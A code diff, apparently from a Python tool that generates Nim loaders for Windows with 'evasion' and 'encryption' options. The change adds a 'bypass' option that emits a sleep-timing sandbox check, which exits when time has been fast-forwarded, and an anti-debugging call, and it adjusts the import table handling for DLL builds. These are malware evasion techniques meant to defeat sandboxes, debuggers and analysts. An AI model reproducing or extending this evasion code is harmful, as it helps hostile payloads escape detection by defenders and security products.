@@ -6,9 +6,9 @@ import modules.iat as iat
 
 def add_import():
     return"""
-import winim/lean
-import winim/core
-
+import winim
+import times
+import os
     """
 
 def generate_main_function(evasion_options,encryption_options):
@@ -33,7 +33,19 @@ def generate_main_function(evasion_options,encryption_options):
             "  ctx.clear()",
             ""
         ])
-    if evasion_options["iat"]:
+
+    if evasion_options["bypass"]:
+            main.extend([
+                "  let time_to_wait = 2.0",
+                "  let start = epochTime()",
+                "  sleep(int(time_to_wait * 1000))",
+                "  let now = epochTime()",
+                "  if now - start < time_to_wait:",
+                "    quit(0)",
+                "  discard check_debbuging()"
+                ])
+  
+    if evasion_options["iat"] and not evasion_options["dll"]:
         main.extend([
             f"  let kernel32 = LoadLibraryA(\"kernel32.dll\")",
             "",
